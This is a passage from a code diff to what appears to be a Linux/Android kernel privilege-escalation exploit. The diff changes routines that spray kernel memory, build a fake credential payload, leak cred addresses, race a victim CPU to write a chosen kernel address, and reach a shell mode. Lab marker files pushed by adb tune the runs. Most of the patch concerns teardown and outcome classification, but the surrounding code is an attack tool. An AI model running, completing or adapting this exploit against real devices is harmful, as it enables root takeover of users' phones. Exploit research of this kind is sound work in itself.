             layout_fail("[-] layout: plant%d crasher on the victim under "
                         "the gate\n", tag);
         }
         if (!g_gate_env && ids.crasher_cpu != g_cpus.victim)
         {
-            kill(T, SIGKILL);
+            plant_kill_group(T);
             waitpid(T, NULL, 0);
             layout_fail("[-] layout: plant%d crasher landed cpu%d, victim "
                         "cpu%d\n", tag, ids.crasher_cpu, g_cpus.victim);
@@ -3733,7 +4509,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
     if (!nrec || !site0)
     {
         trace_stop();
-        kill(T, SIGKILL);
+        plant_kill_group(T);
         waitpid(T, NULL, 0);
         logf("[-] plant%d victim not captured (recs=%d)\n", tag, nrec);
         return;
@@ -3749,7 +4525,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
             base > 0xffffffc000000000ULL)
         {
             trace_stop();
-            kill(T, SIGKILL);
+            plant_kill_group(T);
             waitpid(T, NULL, 0);
             logf("[-] plant%d bad base=%#llx ns=%d np=%d recs=%d\n",
                  tag, base, ns, np, nrec);
@@ -3772,7 +4548,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
     if (nkeep <= VICTIM_IDX)
     {
         trace_stop();
-        kill(T, SIGKILL);
+        plant_kill_group(T);
         waitpid(T, NULL, 0);
         logf("[-] plant%d victim index missing (kept=%d)\n", tag, nkeep);
         return;
@@ -3803,7 +4579,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
         payload = malloc(SOCKBUF);
         if (!payload)
         {
-            kill(T, SIGKILL);
+            plant_kill_group(T);
             waitpid(T, NULL, 0);
             return;
         }
@@ -3836,11 +4612,12 @@ static void run_plant(unsigned long long target, int tag, int mode,
             {
                 logf("[-] plant%d fake cred spills off=%#zx; retryable\n",
                      tag, off);
-                kill(T, SIGKILL);
+                plant_kill_group(T);
                 waitpid(T, NULL, 0);
                 free(payload);
                 payload = NULL;
                 res->retry = 1;
+                res->outcome = TIMER_PLANT_RETRY_OTHER;
                 return;
             }
             for (size_t i = 0; i < sizeof(cand) / sizeof(cand[0]); i++)
@@ -3858,11 +4635,12 @@ static void run_plant(unsigned long long target, int tag, int mode,
             }
             if (!fit)
             {
-                kill(T, SIGKILL);
+                plant_kill_group(T);
                 waitpid(T, NULL, 0);
                 free(payload);
                 payload = NULL;
                 res->retry = 1;
+                res->outcome = TIMER_PLANT_RETRY_OTHER;
                 return;
             }
             build_payload(payload, off, V + g_timer_node_off, target);
@@ -3968,6 +4746,15 @@ static void run_plant(unsigned long long target, int tag, int mode,
     {
         obs.target = (int)T;
         obs.crasher = ids.crasher;
+        obs.locker0 = ids.locker0;
+        obs.landed = -1;
+        {
+            const char *e = getenv("TIMER_OBS_HIST");
+
+            obs.hist = e && atoi(e) != 0;
+            e = getenv("TIMER_OBS_SPIN");
+            obs.spin = e && atoi(e) != 0;
+        }
         atomic_store(&g_obs_stop, 0);
         if (!pthread_create(&obs_th, NULL, leader_observer, &obs))
             obs_started = 1;
@@ -4041,6 +4828,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
         {
             atomic_store(&g_obs_stop, 1);
             pthread_join(obs_th, NULL);
+            log_observer_cpu(&obs);
         }
         atomic_store(&g_burst, 1); /* TAXONOMY BUILD: unblock the sprayers */
         atomic_store(&g_stop_spray, 1);
@@ -4058,6 +4846,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
     {
         atomic_store(&g_obs_stop, 1);
         pthread_join(obs_th, NULL);
+        log_observer_cpu(&obs);
     }
     logf("[+] plant%d target=%d etid=%d zombie code=%d status=%d\n",
          tag, T, etid, si.si_code, si.si_status);
@@ -4093,14 +4882,67 @@ static void run_plant(unsigned long long target, int tag, int mode,
 
             /* execve succeeded: no stale node, safe to reap and retry.  The
              * crash was never released (the gate failed closed, or the crash
-             * lost the line); stop the crasher rather than let it spin out its
-             * wait on the old mm. */
-            if (g_order && ids.crasher > 0)
-                (void)kill(ids.crasher, SIGKILL);
+             * lost the line); classify from the records first (the killer may
+             * still be finishing its arm wait in the same process group that
+             * the teardown below kills), then tear down the whole plant group
+             * (T plus its CLONE_VM helpers) so no helper lingers on the
+             * shared page. */
+            res->arm = g_arm_mode;
+            if (g_stage_page)
+            {
+                res->d_phase = atomic_load(&g_stage_page->d_phase);
+                if (TRIGGER == TRIGGER_CORE_STATE)
+                {
+                    /* Core_state verdict from the records: the arm stamp
+                     * (second_hold) and the crash release (t_crash_flag). */
+                    res->kill_reason =
+                        atomic_load(&g_stage_page->kill_reason);
+                    res->outcome = timer_core_state_outcome(
+                        atomic_load(&g_stage_page->arm_stamped),
+                        atomic_load(&g_stage_page->t_crash_flag) != 0);
+                }
+                else
+                {
+                    /* The killer is a helper that may still be in its own
+                     * arm wait when the victim is reaped; wait briefly for
+                     * its recorded reason before classifying (the arm wait
+                     * is bounded at ARM_WAIT_MS and the killer stores the
+                     * reason before it exits, so the failed-plant cost stays
+                     * small). */
+                    unsigned long long kr_deadline =
+                        now_ns() + 120000000ull;
+
+                    while (!atomic_load(&g_stage_page->kill_reason) &&
+                           now_ns() < kr_deadline)
+                        usleep(1000);
+                    res->kill_reason =
+                        atomic_load(&g_stage_page->kill_reason);
+                    switch (res->kill_reason)
+                    {
+                    case TIMER_KILLED:
+                        res->outcome = TIMER_PLANT_EXEC_SUCCEEDED_KILLED;
+                        break;
+                    case TIMER_KILL_NO_ARM:
+                        res->outcome = TIMER_PLANT_ARM_NOT_STAMPED;
+                        break;
+                    case TIMER_KILL_T4_AFTER_H1:
+                        res->outcome = TIMER_PLANT_T4_AFTER_H1;
+                        break;
+                    default:
+                        res->outcome = TIMER_PLANT_KILLER_MISSING;
+                        break;
+                    }
+                }
+            }
+            else
+            {
+                res->outcome = TIMER_PLANT_KILLER_MISSING;
+            }
+            plant_kill_group(T);
             waitpid(T, &st, 0);
             logf("[-] plant%d exec succeeded (status=%d); retryable\n",
                  tag, si.si_status);
-                res->retry = 1;
+            res->retry = 1;
             free(payload);
             return;
         }
@@ -4211,6 +5053,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
             logf("[tax] B free: pfn=%#llx freed, not reallocated\n", slab_pfn);
         g_held++;
         res->retry = 1;
+        res->outcome = TIMER_PLANT_RETRY_OTHER;
         if (getenv("TIMER_REAP_FREE") && free_seen && !g_tax.slab_pid &&
             !g_tax.foreign_pid && !g_tax.split_pid && !g_tax.block_pid)
         {
@@ -4226,6 +5069,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
             else
                 logf("[tax] B-free reap waitpid errno=%d\n", errno);
             res->ok = 1;
+            res->outcome = TIMER_PLANT_OK;
             free(payload);
             return;
         }
@@ -4245,6 +5089,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
     log_plant_stage(tag, "reap");
     res->A = V + g_timer_node_off;
     res->ok = 1;
+    res->outcome = TIMER_PLANT_OK;
     logf("[+] plant%d write mode=%s target=%#llx\n", tag,
          mode == 2 ? "fake" : "zero", target);
     free(payload);
@@ -4472,12 +5317,12 @@ static unsigned long long leak_cred(unsigned char *raw,
     return 0;
 }
 
-static int wait_child_main(const char *mode, int wake_fd)
+static int wait_child_main(const char *mode, int wake_fd, int start_cpu)
 {
     struct child_report rep;
     char ch;
     struct child_hello hello;
-    int exec_cpu = sched_getcpu();
+    int exec_cpu = start_cpu;
     volatile unsigned *wake = NULL;
 
     /* The leak child was pinned to the victim CPU for the exec's cred
@@ -4857,6 +5702,28 @@ static int probe_main(const char *profile_path)
     return 0;
 }
 
+/* A lab marker file, looked up beside the run (GHOSTLOCK_HOME), on the shared
+ * storage and in the shell-writable temp dir.  Readable by the app uid in the
+ * home and by the shell uid on the Shizuku path, so either launch route can
+ * enable a diagnostic with one pushed file. */
+static int main_marker(const char *name, char *out, size_t n)
+{
+    static const char *const dirs[] = { NULL, "/sdcard", "/data/local/tmp" };
+    const char *home = getenv("GHOSTLOCK_HOME");
+
+    for (size_t i = 0; i < sizeof dirs / sizeof dirs[0]; i++)
+    {
+        const char *d = i ? dirs[i] : home;
+
+        if (!d)
+            continue;
+        snprintf(out, n, "%s/%s", d, name);
+        if (access(out, R_OK) == 0)
+            return 1;
+    }
+    return 0;
+}
+
 int main(int argc, char **argv)
 {
     unsigned char *raw;
@@ -4869,11 +5736,47 @@ int main(int argc, char **argv)
     const char *tuning_path = NULL;
     const char *vr_tag_clear = NULL;
     const char *mode;
+    /* The CPU this process started on: for the leak child this is the CPU
+     * the execve (and its cred allocation) ran on, sampled before any
+     * startup work (marker probes, the profile parse) can migrate the task.
+     * The parent reads exactly this CPU's trace buffer. */
+    const int start_cpu = sched_getcpu();
 
     setvbuf(stdout, NULL, _IONBF, 0);
     /* A broken pipe (the arm timeout path, a closed spray socket) must not
      * kill a helper thread. */
     signal(SIGPIPE, SIG_IGN);
+    /* Lab markers: the observer histogram can be enabled without an app-side
+     * contract.  A marker file in the run's home, /sdcard or /data/local/tmp
+     * sets the diagnostic environment before any plant.  The timer runs as the
+     * shell uid on the Shizuku path, so an `adb push` to /sdcard is enough for
+     * a user series; on a rooted rig the same file can go in the home or
+     * /data/local/tmp.  See
+     * docs/analysis/timer-arm-observer-histogram-rationale.md. */
+    {
+        char mp[272];
+
+        if (!getenv("TIMER_OBS_HIST") &&
+            main_marker("timer.obs_hist", mp, sizeof mp))
+            setenv("TIMER_OBS_HIST", "1", 1);
+        if (!getenv("TIMER_OBS_SPIN") &&
+            main_marker("timer.obs_spin", mp, sizeof mp))
+            setenv("TIMER_OBS_SPIN", "1", 1);
+        /* Forced no-'D' (the h1 escalation test) and a forced initial h1 arm
+         * (the A/B): the same one-file delivery as the histogram markers. */
+        if (!getenv("TIMER_OBS_NO_D") &&
+            main_marker("timer.obs_no_d", mp, sizeof mp))
+            setenv("TIMER_OBS_NO_D", "1", 1);
+        if (!getenv("TIMER_OBS_POST") &&
+            main_marker("timer.obs_post", mp, sizeof mp))
+            setenv("TIMER_OBS_POST", "1", 1);
+        if (!getenv("TIMER_ARM") &&
+            main_marker("timer.arm_d", mp, sizeof mp))
+            setenv("TIMER_ARM", "d", 1);
+        if (!getenv("TIMER_ARM") &&
+            main_marker("timer.arm_h1", mp, sizeof mp))
+            setenv("TIMER_ARM", "h1", 1);
+    }
 
     while (argi < argc)
     {
@@ -5011,7 +5914,8 @@ int main(int argc, char **argv)
 
     if (!strcmp(mode, "wait"))
         return wait_child_main(argi + 1 < argc ? argv[argi + 1] : "verify",
-                               argi + 2 < argc ? atoi(argv[argi + 2]) : -1);
+                               argi + 2 < argc ? atoi(argv[argi + 2]) : -1,
+                               start_cpu);
 
     if (!strcmp(mode, "shell"))
         shell_mode = 1;
